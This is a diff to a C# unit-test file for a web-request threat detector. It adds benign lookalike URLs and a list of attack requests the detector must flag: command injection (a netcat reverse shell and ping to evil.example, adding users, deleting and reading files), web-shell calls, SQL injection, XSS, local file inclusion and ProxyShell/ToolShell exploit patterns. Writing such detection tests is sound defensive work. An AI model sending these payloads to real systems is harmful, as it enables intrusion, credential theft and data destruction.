@@ -223,7 +223,92 @@ public class NucleiDistillerTests
         GET /search?q=O'Brien   apostrophe
         GET /awstats/awredir.pl?url=www.example.com   awstats
         GET /arrivals/list.aspx?from=1&to=2   page
+        GET /search?q=diet+%26+type+2+diabetes   search
+        GET /search?q=ethernet+%26+cat+5+cable   search
+        GET /search?q=cat6+%7C+cat+5   search
+        GET /ticket?title=Login+error+%7C+ID+4521   page title
+        GET /search?q=python+%26+bash   search
+        GET /jobs?skills=python%7Cbash%7Cpowershell   skills list
+        GET /api/items?fields=address1|id|name   field list
+        GET /api/items?fields=address1;id   field list
+        GET /api/items?sort=2|id   sort list
+        GET /search?q=javascript:+node.js+tutorial   search
+        GET /search?q=JavaScript:+async/await   search
+        GET /search?q=JavaScript:+Array.map   search
+        GET /shop?page=1&&id=7&cat=3   doubled separator
+        GET /shop?page=1&&id   doubled separator, bare
+        GET /shop?page=1&amp;&amp;cat[]=3   doubled &amp;
+        GET /item?page=2&ls=5&ping[]=1   parameters named as commands
+        GET /a?b=1&c=2&d=x%26y   encoded &
+        GET /r%26d/id   path with &
+        GET /cats%20%26%20dogs/cat%204   path with &
+        GET /connector.php?cmd=open&target=l1_Lw&init=1   elFinder
+        GET /connector.php?cmd=info&targets[]=l1_Lw&compare=1   elFinder
+        GET /odata/Items?$filter=id+eq+5+and+type+eq+2   OData
+        GET /odata/Items?$filter=(price+gt+1)+and+(1+eq+1)   OData
+        GET /search?q=black+%26+white   search
+        GET /search?q=AT%26T   search
+        GET /search?q=M%26S;+sale   search
         """;
+
+    // Textbook attacks (Peggy's list, less those that look like something
+    // ordinary: STATUS says which).
+    private const string Attacks = """
+        GET /ping.aspx?ip=192.0.2.1%26dir+C:\   Windows: list a drive
+        GET /ping.aspx?ip=192.0.2.1%26type+C:\inetpub\wwwroot\web.config   Windows: read a file
+        GET /ping.aspx?ip=192.0.2.1%26type+web.config   Windows: read a file
+        GET /ping.aspx?ip=192.0.2.1%7Cnet+user   Windows: list users
+        GET /ping.aspx?ip=192.0.2.1%26net+user+x+y+/add   Windows: add a user
+        GET /ping.aspx?ip=192.0.2.1%26cmd.exe   Windows: shell
+        GET /ping.aspx?ip=192.0.2.1;ping+evil.example   call home
+        GET /ping.aspx?ip=192.0.2.1;nc+evil.example+4444   reverse shell
+        GET /ping.aspx?ip=192.0.2.1;rm+index.php   delete
+        GET /ping.aspx?ip=192.0.2.1;cat+index.php   read a file
+        GET /ping.aspx?ip=192.0.2.1;echo+pwned   echo test
+        GET /ping.aspx?ip=192.0.2.1;cat+/etc/passwd   read a file
+        GET /ping.aspx?ip=192.0.2.1;ls+-la   list
+        GET /ping.aspx?ip=;ls   list
+        GET /ping.aspx?ip=192.0.2.1;whoami   whoami
+        GET /ping.aspx?ip=192.0.2.1;/bin/cat+/etc/passwd   full path
+        GET /ping.aspx?ip=192.0.2.1%0Aid   newline
+        GET /shell.aspx?cmd=dir+C:\   web shell
+        GET /shell.aspx?cmd=net+user   web shell
+        GET /shell.aspx?cmd=tasklist   web shell
+        GET /shell.aspx?cmd=/bin/cat+/etc/passwd   web shell, full path
+        GET /shell.aspx?cmd[]=whoami   web shell, array
+        GET /item?id=1;drop+table+users--   SQL, no quote
+        GET /item?id=1';drop/**/table/**/users--   SQL, comments for spaces
+        GET /item?id=1';drop+table+users--   SQL
+        GET /item?id=1+union/**/select/**/1,2   SQL
+        GET /item?id=1+union+select+password+from+users   SQL
+        GET /item?id=1+UnIoN+AlL+SeLeCt+NuLl   SQL
+        GET /item?id=1'+and+'1'='1   SQL
+        GET /go?u=javascript:alert(1)   XSS
+        GET /go?u=javascript:void+0;alert(1)   XSS
+        GET /go?u=javascript:alert%60 1%60   XSS
+        GET /index.php?page=/etc/passwd   LFI
+        GET /index.php?page=/etc/passwd%00.html   LFI
+        GET /index.php?page=file:///etc/passwd   LFI
+        GET /index.php?page=//etc//passwd   LFI
+        GET /index.php?page=C:\Windows\win.ini   LFI, Windows
+        GET /autodiscover/autodiscover.json?@evil.example/owa/?&Email=autodiscover/autodiscover.json%3F@evil.example   ProxyShell
+        POST /autodiscover/autodiscover.json?@evil.example/PowerShell/?X-Rps-CAT=AA&Email=autodiscover/autodiscover.json%3F@evil.example   ProxyShell, PowerShell
+        GET /autodiscover/autodiscover.json?@evil.example/mapi/nspi   ProxyShell, no Email
+        POST /_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx   ToolShell
+        POST /_layouts/15/ToolPane.aspx?DisplayMode=Edit&foo=/ToolPane.aspx   ToolShell, other name
+        """;
+
+    [Fact]
+    public void Textbook_attacks_are_named()
+    {
+        var missed = new List<string>();
+        foreach (var line in Attacks.Split('\n').Select(l => l.TrimEnd('\r')))
+        {
+            var t = line.Split("   ")[0].Split(' ', 2)[1].Split('?', 2);
+            if (ThreatSignals.Of(t[0], t[1]) is null && CveSignatures.Current.Match(line.Split(' ')[0], t[0], t[1]).Count == 0) missed.Add(line);
+        }
+        Assert.True(missed.Count == 0, string.Join("\n", missed));
+    }
 
     [Fact]
     public void No_signature_matches_ordinary_use_of_a_product()
@@ -238,7 +323,7 @@ public class NucleiDistillerTests
             if (found != "") wrong.Add(line + ": " + found);
             if (ThreatSignals.Of(target[0], target.Length > 1 ? target[1] : null) is { } threat) wrong.Add(line + ": " + threat);
         }
-        Assert.Empty(wrong);
+        Assert.True(wrong.Count == 0, string.Join("\n", wrong));
     }
 
     [Theory]
@@ -246,6 +331,7 @@ public class NucleiDistillerTests
     [InlineData("POST", "/autodiscover/autodiscover.json?@evil.example/powershell/?X-Rps-CAT=AAAA&Email=autodiscover/autodiscover.json%3F@evil.example", "CVE-2021-34473")]
     [InlineData("POST", "/_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx", "CVE-2025-53770")]
     [InlineData("POST", "/_layouts/16/ToolPane.aspx/abc?DisplayMode=Edit&a=/ToolPane.aspx", "CVE-2025-53770")]
+    [InlineData("POST", "/_layouts/15/ToolPane.aspx?DisplayMode=Edit&foo=/ToolPane.aspx", "CVE-2025-53770")]
     [InlineData("GET", "/server-info.action?bootstrapStatusProvider.applicationConfig.setupComplete=0&cache1", "CVE-2023-22515")]
     [InlineData("GET", "/hax?jsp=/app/rest/server;.jsp", "CVE-2024-27198")]
     [InlineData("POST", "/_layouts/15/ToolPane.aspx?DisplayMode=Edit", "")]   // SharePoint's own
